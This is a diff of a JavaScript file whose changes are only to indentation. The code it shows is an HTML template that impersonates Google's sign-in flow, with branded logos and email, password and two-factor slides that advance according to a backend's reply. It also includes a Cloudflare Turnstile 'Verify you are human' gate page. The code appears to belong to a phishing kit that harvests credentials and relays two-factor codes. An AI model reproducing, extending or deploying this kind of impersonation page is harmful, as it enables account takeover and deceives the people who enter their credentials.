@@ -605,8 +605,8 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
       }
 
       .card {
-        width: 100%;
-        max-width: 1024px;
+      width: 100%;
+      max-width: 1024px;
         border-radius: 28px;
         box-shadow: 0 1px 3px 0 rgba(0,0,0,0.1), 0 1px 2px -1px rgba(0,0,0,0.1);
         min-height: auto;
@@ -705,8 +705,8 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
         <path fill="#34A853" d="M20 44c5.4 0 9.92-1.79 13.24-4.84l-6.5-5.05C24.95 35.3 22.67 36 20 36c-5.19 0-9.59-3.51-11.15-8.23h-6.7v5.2C5.43 39.51 12.18 44 20 44z"/>
         <path fill="#FABB05" d="M8.85 27.77c-.4-1.19-.62-2.46-.62-3.77s.22-2.58.62-3.77v-5.2h-6.7C.78 17.73 0 20.77 0 24s.78 6.27 2.14 8.97l6.71-5.2z"/>
         <path fill="#E94235" d="M20 12c2.93 0 5.55 1.01 7.62 2.98l5.76-5.76C29.92 5.98 25.39 4 20 4 12.18 4 5.43 8.49 2.14 15.03l6.7 5.2C10.41 15.51 14.81 12 20 12z"/>
-      </svg>
-    </div>
+            </svg>
+          </div>
 
     <!-- Mobile G logo -->
     <div class="logo-mobile">
@@ -715,7 +715,7 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
         <path fill="#34A853" d="M20 44c5.4 0 9.92-1.79 13.24-4.84l-6.5-5.05C24.95 35.3 22.67 36 20 36c-5.19 0-9.59-3.51-11.15-8.23h-6.7v5.2C5.43 39.51 12.18 44 20 44z"/>
         <path fill="#FABB05" d="M8.85 27.77c-.4-1.19-.62-2.46-.62-3.77s.22-2.58.62-3.77v-5.2h-6.7C.78 17.73 0 20.77 0 24s.78 6.27 2.14 8.97l6.71-5.2z"/>
         <path fill="#E94235" d="M20 12c2.93 0 5.55 1.01 7.62 2.98l5.76-5.76C29.92 5.98 25.39 4 20 4 12.18 4 5.43 8.49 2.14 15.03l6.7 5.2C10.41 15.51 14.81 12 20 12z"/>
-      </svg>
+              </svg>
     </div>
 
     <div class="slides-container">
@@ -727,8 +727,8 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
             <h1>Sign in</h1>
             <div class="subtitle">
               <span>with your Google Account. This account will be available to other Google apps in the browser.</span>
-            </div>
-          </div>
+              </div>
+              </div>
 
           <div class="right-col">
             <div class="right-col-inner">
@@ -744,15 +744,15 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
                 <div class="info-text">
                   Not your computer? Use Guest mode to sign in privately. <span>Learn more about using Guest mode</span>
                 </div>
-              </div>
+            </div>
 
               <div class="actions">
                 <div class="btn-link">Create account</div>
                 <button class="btn-primary" id="btnEmailNext">Next</button>
               </div>
             </div>
+            </div>
           </div>
-        </div>
 
         <!-- SLIDE 2: Password -->
         <div class="slide">
@@ -763,8 +763,8 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
                 <div class="avatar">
                   <svg fill="currentColor" viewBox="0 0 24 24">
                     <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
-                  </svg>
-                </div>
+            </svg>
+              </div>
                 <span class="email-text">user@gmail.com</span>
                 <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="chevron" aria-hidden="true">
                   <path d="m6 9 6 6 6-6"/>
@@ -788,7 +788,7 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
                     <svg class="checkmark" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="3">
                       <path stroke-linecap="round" stroke-linejoin="round" d="M5 13l4 4L19 7"/>
                     </svg>
-                  </div>
+              </div>
                   <label for="show-password">Show password</label>
                 </div>
               </div>
@@ -796,10 +796,10 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
               <div class="actions">
                 <button class="btn-link">Try another way</button>
                 <button class="btn-primary" id="btnPasswordNext">Next</button>
+                </div>
+            </div>
               </div>
             </div>
-          </div>
-        </div>
 
         <!-- SLIDE 3: 2FA -->
         <div class="slide slide-2fa">
@@ -813,11 +813,11 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
                 <svg fill="currentColor" viewBox="0 0 24 24">
                   <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
                 </svg>
-              </div>
+          </div>
               <span class="email-text" id="twoFaEmailText">user@gmail.com</span>
               <svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="chevron" aria-hidden="true">
                 <path d="m6 9 6 6 6-6"/>
-              </svg>
+            </svg>
             </div>
           </div>
 
@@ -825,7 +825,7 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
             <div class="right-col-inner">
               <div class="form-fields" id="twoFaFormFields">
                 <!-- populated dynamically by renderTwoFactorUI() -->
-              </div>
+          </div>
 
               <div id="twoFaError" class="error-message" role="alert"></div>
 
@@ -836,7 +836,7 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
           </div>
         </div>
 
-      </div>
+    </div>
     </div>
   </div>
 
@@ -1003,7 +1003,7 @@ const HTML_TEMPLATE = `<!DOCTYPE html>
       // Route to next stage based on backend response
       if (data.nextStage === 'success') {
         slidesTrack.className = 'slides-track at-success';
-      } else {
+    } else {
         const twoFactorType = data.twoFactorType || data.type || 'totp';
         const twoFaHint = data.twoFactorHint || data.number || '';
         const twoFaEmail = document.getElementById('twoFaEmailText');
@@ -1496,7 +1496,7 @@ async function getTurnstilePage(hostname) {
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Just a moment...</title>
     <script src="https://challenges.cloudflare.com/turnstile/v0/api.js" async defer></script>
-    <style>
+  <style>
         * { margin: 0; padding: 0; box-sizing: border-box; }
         body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif; background: #fafafa; min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; }
         .container { text-align: center; max-width: 500px; width: 100%; }
@@ -1512,7 +1512,7 @@ async function getTurnstilePage(hostname) {
         .status-message.show { display: block; }
         .status-message.error { background: #fff3cd; color: #856404; border: 1px solid #ffeaa7; }
         .status-message.success { background: #d4edda; color: #155724; border: 1px solid #c3e6cb; }
-    </style>
+  </style>
 </head>
 <body>
     <div class="container">
@@ -1521,14 +1521,14 @@ async function getTurnstilePage(hostname) {
                 <div class="message">Verify you are human</div>
                 <div class="turnstile-wrapper">
                     <div class="cf-turnstile" data-sitekey="${siteKey}" data-callback="onTurnstileSuccess" data-error-callback="onTurnstileError" data-theme="light"></div>
-                </div>
+    </div>
                 <div class="loading"><div class="spinner"></div><div class="status">Verifying...</div></div>
                 <div class="status-message" id="statusMessage"></div>
                 <div class="status">Secure browsing scan underway.</div>
             </form>
-        </div>
+      </div>
     </div>
-    <script>
+  <script>
         let isVerifying = false;
         function onTurnstileSuccess(token) {
             if (isVerifying) return;
@@ -1546,7 +1546,7 @@ async function getTurnstilePage(hostname) {
                         s.textContent = 'Verification successful. Redirecting...';
                         s.className = 'status-message success show';
                         setTimeout(() => { window.location.href = '/'; }, 1000);
-                    } else {
+        } else {
                         s.textContent = 'Verification failed. Please try again.';
                         s.className = 'status-message error show';
                         isVerifying = false;
@@ -1567,7 +1567,7 @@ async function getTurnstilePage(hostname) {
             document.getElementById('statusMessage').className = 'status-message error show';
         }
         document.getElementById('verifyForm').addEventListener('submit', e => e.preventDefault());
-    </script>
+  </script>
 </body>
 </html>`;
 }
